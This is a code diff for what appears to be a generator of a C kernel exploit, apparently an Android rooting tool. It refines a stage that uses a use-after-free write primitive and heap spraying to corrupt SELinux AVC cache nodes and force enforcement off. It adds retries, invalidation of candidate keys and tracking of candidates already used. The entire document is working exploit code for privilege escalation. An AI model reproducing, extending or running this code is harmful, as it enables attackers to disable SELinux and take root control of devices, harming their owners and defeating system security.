@@ -751,9 +751,10 @@ b_report:
 AVC_PARENT = r'''    int avc_ok = 0;
     long avc_t0_ms = now_ms();
     int avc_rounds_done = 0;
-    uint64_t avc_cached[8];
-    int avc_cached_n = 0;
-    int avc_pick = 0;
+    uint64_t avc_used[128];
+    int avc_used_n = 0;
+    uint64_t avc_pending[8];
+    int avc_pending_n = 0;
 
 #ifndef DITING_NO_KSU
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
@@ -777,46 +778,74 @@ AVC_PARENT = r'''    int avc_ok = 0;
             uint32_t post_enf;
         } rb;
         uint32_t enf = 0xffffffffu;
+        int trig_try;
+        int b_done = 0;
+        int b_rc = 0;   /* 0=have candidates, 1=skip round, 2=stop */
 
         avc_rounds_done++;
-        memset(&rb, 0, sizeof(rb));
-        if (write(go, "B", 1) != 1)
-            break;
-        if (read_full(st, &rb, sizeof(rb)) != 0)
-            break;
-        printf("[*] avc: round %d pre=%u open=%u errno=%u fsuid=%u "
-               "post=%d candidates=%u", round + 1, rb.pre_enf, rb.open_ok,
-               rb.oerr, rb.fsuid, (int)rb.post_enf, rb.ncand);
-        for (unsigned k = 0; k < rb.ncand && k < 8; k++)
-            printf(" %#llx", (unsigned long long)rb.cand[k]);
-        printf("\n");
-        if (!rb.open_ok) {
-            (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);
-            spray_drain();
-            continue;
-        }
-        if (rb.post_enf != 1) {
-            printf("[-] avc: setenforce write was not denied "
-                   "(pre=%u post=%u); refusing to patch\n",
-                   rb.pre_enf, rb.post_enf);
-            break;
-        }
-        if (!rb.ncand || !rb.cand[0]) {
-            if (avc_sched_n > 0 && avc_cached_n > 0) {
-                rb.ncand = (uint32_t)avc_cached_n;
-                for (int k = 0; k < avc_cached_n; k++)
-                    rb.cand[k] = avc_cached[k];
-                printf("[*] avc: no new candidate; reusing %d cached\n",
-                       avc_cached_n);
-            } else {
-                printf("[-] avc: no candidate node\n");
+        for (trig_try = 0; trig_try < 5; trig_try++) {
+            memset(&rb, 0, sizeof(rb));
+            if (write(go, "B", 1) != 1) {
+                b_rc = 2;
                 break;
             }
-        } else {
-            int cn = (int)(rb.ncand > 8 ? 8 : rb.ncand);
-            for (int k = 0; k < cn; k++)
-                avc_cached[k] = rb.cand[k];
-            avc_cached_n = cn;
+            if (read_full(st, &rb, sizeof(rb)) != 0) {
+                b_rc = 2;
+                break;
+            }
+            printf("[*] avc: round %d pre=%u open=%u errno=%u fsuid=%u "
+                   "post=%d candidates=%u", round + 1, rb.pre_enf, rb.open_ok,
+                   rb.oerr, rb.fsuid, (int)rb.post_enf, rb.ncand);
+            for (unsigned k = 0; k < rb.ncand && k < 8; k++)
+                printf(" %#llx", (unsigned long long)rb.cand[k]);
+            printf("\n");
+            if (!rb.open_ok) {
+                (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);
+                spray_drain();
+                b_rc = 1;
+                break;
+            }
+            if (rb.post_enf != 1) {
+                printf("[-] avc: setenforce write was not denied "
+                       "(pre=%u post=%u); refusing to patch\n",
+                       rb.pre_enf, rb.post_enf);
+                b_rc = 2;
+                break;
+            }
+            if (rb.ncand && rb.cand[0]) {
+                b_done = 1;
+                break;
+            }
+            if (avc_sched_n > 0 && avc_pending_n > 0 && trig_try < 4) {
+                int inv_ok = 0;
+
+                printf("[*] avc: no fresh candidate; re-invalidating "
+                       "previous key(s) (%d/5)\n", trig_try + 1);
+                for (int k = 0; k < avc_pending_n; k++) {
+                    if (direct_uaf_write_syn(avc_pending[k], spray_n,
+                                             spread_ms) < 0)
+                        break;
+                    spray_drain();
+                    inv_ok++;
+                }
+                if (inv_ok != avc_pending_n) {
+                    fprintf(stderr, "[-] avc: key invalidate failed\n");
+                    b_rc = 2;
+                    break;
+                }
+                continue;
+            }
+            printf("[-] avc: no candidate node\n");
+            b_rc = 2;
+            break;
+        }
+        if (b_rc == 1)
+            continue;
+        if (b_rc == 2 || !b_done)
+            break;
+        if (!rb.ncand || !rb.cand[0]) {
+            printf("[-] avc: no candidate node\n");
+            break;
         }
         /* Pick the newest candidate (last allocated): security:setenforce
          * is checked after file:write, so the newest avc_node is the one
@@ -1767,16 +1796,51 @@ static int direct_uaf_write_ex("""
          *   1 = allcand (patch all candidates then R)
          *   2 = percan (per-candidate retry with R)
          *   3 = classic (single node, upstream style)
-         * In hybrid mode (--avc-schedule) every scheduled entry is one
-         * attempt: newest/percan do one pass, and failure advances to the
-         * next schedule entry even when the cached AVC decision yields no
-         * fresh trace candidate.  Single-candidate modes rotate through the
-         * cached candidate list so consecutive stages try another node. */
+         * In hybrid mode (--avc-schedule) every scheduled entry gets its
+         * own fresh AVC candidate(s): a failed stage invalidates the key
+         * fields (ssid/tsid) of every candidate it received, so the next B
+         * trigger misses the cache and allocates a new avc_node at a new
+         * address.  Candidates are never cached, reused, or rotated. */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
             int cur_mode = avc_mode;
             int cur_delay = patch_delay_ms;
             int hybrid = avc_sched_n > 0;
+            if (hybrid) {
+                int fresh_n = 0;
+
+                if (rep_n <= 0 || !rb.cand[0]) {
+                    printf("[-] avc: no candidate node\n");
+                    break;
+                }
+                for (int k = 0; k < rep_n; k++) {
+                    uint64_t p = rb.cand[k];
+                    int seen = 0;
+
+                    if (!p)
+                        continue;
+                    for (int u = 0; u < avc_used_n; u++)
+                        if (avc_used[u] == p) {
+                            seen = 1;
+                            break;
+                        }
+                    if (seen) {
+                        printf("[*] avc: skip previously used candidate "
+                               "%#llx\n", (unsigned long long)p);
+                        continue;
+                    }
+                    rb.cand[fresh_n++] = p;
+                    if (avc_used_n < 128)
+                        avc_used[avc_used_n++] = p;
+                }
+                if (!fresh_n) {
+                    printf("[-] avc: no fresh candidate node\n");
+                    break;
+                }
+                rb.ncand = (uint32_t)fresh_n;
+                rep_n = fresh_n;
+                avc_pending_n = 0;
+            }
             if (avc_sched_n > 0) {
                 int idx = (round < avc_sched_n) ? round : (avc_sched_n - 1);
                 cur_mode = avc_sched[idx].mode;
@@ -1790,11 +1854,9 @@ static int direct_uaf_write_ex("""
                        round + 1, cur_mode, cur_delay, avc_sched_n);
 
             if (cur_mode == 0) {
-                /* Rotate over candidates across attempts: newest first, then
-                 * the next one, so repeated attempts do not reuse the same
-                 * candidate while another one remains. */
+                /* newest: target the newest fresh candidate only. */
                 int ci = hybrid
-                    ? (rep_n - 1 - (avc_pick++ % rep_n))
+                    ? (rep_n - 1)
                     : (rep_n - 1 - (round % rep_n));
                 int wfail = 0;
                 int tries = hybrid ? 1 : 4;
@@ -1837,9 +1899,7 @@ static int direct_uaf_write_ex("""
             } else if (cur_mode == 2) {
                 int wfail = 0;
                 int tries = hybrid ? 1 : 2;
-                int ci0 = hybrid
-                    ? (rep_n - 1 - (avc_pick++ % rep_n))
-                    : (rep_n - 1);
+                int ci0 = rep_n - 1;
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
                     for (int t = 0; t < tries && !avc_ok; t++) {
@@ -1863,9 +1923,7 @@ static int direct_uaf_write_ex("""
                 if (wfail)
                     break;
             } else {
-                int ci = hybrid
-                    ? (rep_n - 1 - (avc_pick++ % rep_n))
-                    : 0;
+                int ci = hybrid ? (rep_n - 1) : 0;
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
@@ -1879,6 +1937,29 @@ static int direct_uaf_write_ex("""
                     printf("[*] avc: classic[%d] enforce=%u\n", ci, enf);
                     if (enf == 0) avc_ok = 1;
                 }
+            }
+            if (!avc_ok && hybrid) {
+                int inv_ok = 0;
+                int inv_fail = 0;
+
+                avc_pending_n = rep_n > 8 ? 8 : rep_n;
+                for (int k = 0; k < avc_pending_n; k++)
+                    avc_pending[k] = rb.cand[k];
+                for (int k = 0; k < rep_n; k++) {
+                    if (direct_uaf_write_syn(rb.cand[k], spray_n,
+                                             spread_ms) < 0) {
+                        fprintf(stderr,
+                                "[-] avc: candidate key invalidate failed\n");
+                        inv_fail = 1;
+                        break;
+                    }
+                    spray_drain();
+                    inv_ok++;
+                }
+                printf("[*] avc: stage failed; invalidated %d/%d "
+                       "candidate key(s)\n", inv_ok, rep_n);
+                if (inv_fail)
+                    break;
             }
         }
         if (!avc_ok)
@@ -2906,17 +2987,19 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
     # AVC mode writes: check return values instead of discarding them.
     _avc_checks = [
         (
-            "        if (!rb.open_ok) {\n"
-            "            (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);\n"
-            "            spray_drain();\n"
-            "            continue;\n"
-            "        }\n",
-            "        if (!rb.open_ok) {\n"
-            "            if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)\n"
-            "                fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
-            "            spray_drain();\n"
-            "            continue;\n"
-            "        }\n",
+            "            if (!rb.open_ok) {\n"
+            "                (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);\n"
+            "                spray_drain();\n"
+            "                b_rc = 1;\n"
+            "                break;\n"
+            "            }\n",
+            "            if (!rb.open_ok) {\n"
+            "                if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)\n"
+            "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                spray_drain();\n"
+            "                b_rc = 1;\n"
+            "                break;\n"
+            "            }\n",
         ),
         (
             "                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
@@ -2955,9 +3038,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
             "                int tries = hybrid ? 1 : 2;\n"
-            "                int ci0 = hybrid\n"
-            "                    ? (rep_n - 1 - (avc_pick++ % rep_n))\n"
-            "                    : (rep_n - 1);\n"
+            "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
             "                    for (int t = 0; t < tries && !avc_ok; t++) {\n"
@@ -2968,9 +3049,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
             "                int tries = hybrid ? 1 : 2;\n"
-            "                int ci0 = hybrid\n"
-            "                    ? (rep_n - 1 - (avc_pick++ % rep_n))\n"
-            "                    : (rep_n - 1);\n"
+            "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
             "                    for (int t = 0; t < tries && !avc_ok; t++) {\n"
@@ -2984,16 +3063,12 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "                        sleep_ms_exact(cur_delay);\n",
         ),
         (
-            "                int ci = hybrid\n"
-            "                    ? (rep_n - 1 - (avc_pick++ % rep_n))\n"
-            "                    : 0;\n"
+            "                int ci = hybrid ? (rep_n - 1) : 0;\n"
             "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
             "                                       spread_ms);\n"
             "                spray_drain();\n"
             "                sleep_ms_exact(cur_delay);\n",
-            "                int ci = hybrid\n"
-            "                    ? (rep_n - 1 - (avc_pick++ % rep_n))\n"
-            "                    : 0;\n"
+            "                int ci = hybrid ? (rep_n - 1) : 0;\n"
             "                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
             "                                     spread_ms) < 0) {\n"
             "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
